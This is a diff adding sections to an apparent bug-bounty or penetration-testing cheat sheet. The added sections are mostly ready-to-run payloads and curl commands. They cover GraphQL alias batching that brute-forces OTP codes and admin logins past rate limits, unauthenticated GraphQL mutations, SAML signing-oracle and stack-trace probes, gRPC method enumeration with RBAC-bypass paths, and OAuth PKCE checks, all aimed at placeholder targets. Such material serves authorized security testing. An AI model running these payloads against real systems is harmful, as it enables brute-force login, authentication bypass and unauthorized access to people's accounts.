@@ -323,3 +323,100 @@ function executeOperation(uint amount) external {
 // 3. Interact with protocol at manipulated price
 // 4. Swap back and repay
 ```
+
+## GraphQL Alias Batching (Rate Limit Bypass)
+
+```graphql
+# 10 OTP attempts in 1 request:
+mutation BatchBrute {
+  a1: verifyOtp(token: "000001") { success }
+  a2: verifyOtp(token: "000002") { success }
+  a3: verifyOtp(token: "000003") { success }
+  a4: verifyOtp(token: "000004") { success }
+  a5: verifyOtp(token: "000005") { success }
+  a6: verifyOtp(token: "000006") { success }
+  a7: verifyOtp(token: "000007") { success }
+  a8: verifyOtp(token: "000008") { success }
+  a9: verifyOtp(token: "000009") { success }
+  a10: verifyOtp(token: "000010") { success }
+}
+
+# 10 login attempts in 1 request:
+mutation BatchLogin {
+  a1: login(username: "admin", password: "pass1") { token }
+  a2: login(username: "admin", password: "pass2") { token }
+  a3: login(username: "admin", password: "pass3") { token }
+}
+```
+
+## GraphQL Auth Bypass Testing
+
+```bash
+# Test mutation without auth:
+curl -X POST target/graphql -H "Content-Type: application/json" \
+  -d '{"query":"mutation { logout(userName: \"admin\") { success } }"}'
+
+# Test with fake auth (should get same response if no middleware):
+curl -X POST target/graphql -H "Content-Type: application/json" \
+  -H "Authorization: Bearer invalidtoken123" \
+  -d '{"query":"mutation { logout(userName: \"admin\") { success } }"}'
+
+# Clairvoyance (schema recon without introspection):
+curl -X POST target/graphql -H "Content-Type: application/json" \
+  -d '{"query":"{ usr }"}'
+# Response: "Did you mean \"user\"?"
+```
+
+## SAML Payloads
+
+```bash
+# SAML signing oracle test:
+curl -X POST 'https://target.com/saml/sso' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode 'status={"primaryCode":"urn:oasis:names:tc:SAML:2.0:status:Success"}'
+
+# Empty body (trigger stack trace):
+curl -X POST 'https://target.com/saml/sso' \
+  -H 'Content-Type: application/x-www-form-urlencoded' -d ''
+
+# SAML ACS endpoint test:
+curl -X POST 'https://target.com/_hcms/mem/saml/acs' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode "SAMLResponse=<base64-encoded-assertion>"
+```
+
+## gRPC Method Enumeration
+
+```bash
+# Enumerate gRPC methods via Envoy error messages:
+for resource in accounts users orders holdings portfolios wallets transactions currencies; do
+  echo -n "$resource: "
+  curl -s "https://target.com/v1/${resource}/" | grep -oP 'method = /[^"]+' || echo "no leak"
+done
+
+# Test non-v1 paths (may bypass RBAC):
+for resource in accounts users orders holdings; do
+  echo -n "non-v1 $resource: "
+  curl -s -o /dev/null -w "%{http_code}" "https://target.com/${resource}/"
+done
+```
+
+## OAuth Code Leakage Detection
+
+```bash
+# Check for analytics on callback page:
+curl -s "https://target.com/callback?code=test&state=test" | \
+  grep -oiE 'gtag|G-[A-Z0-9]+|ga4|logrocket|lrkt|segment|amplitude|mixpanel|heap' | sort -u
+
+# PKCE enforcement check:
+curl -X POST "https://auth.target.com/token" \
+  -d "grant_type=authorization_code&code=fake&client_id=CLIENT_ID&redirect_uri=REDIRECT"
+# invalid_grant = PKCE NOT enforced
+# invalid_request = PKCE enforced
+
+# Public client check:
+curl -X POST "https://auth.target.com/token" \
+  -d "grant_type=authorization_code&code=fake&client_id=CLIENT_ID"
+# invalid_grant = public client (no secret needed)
+# invalid_client = confidential client
+```
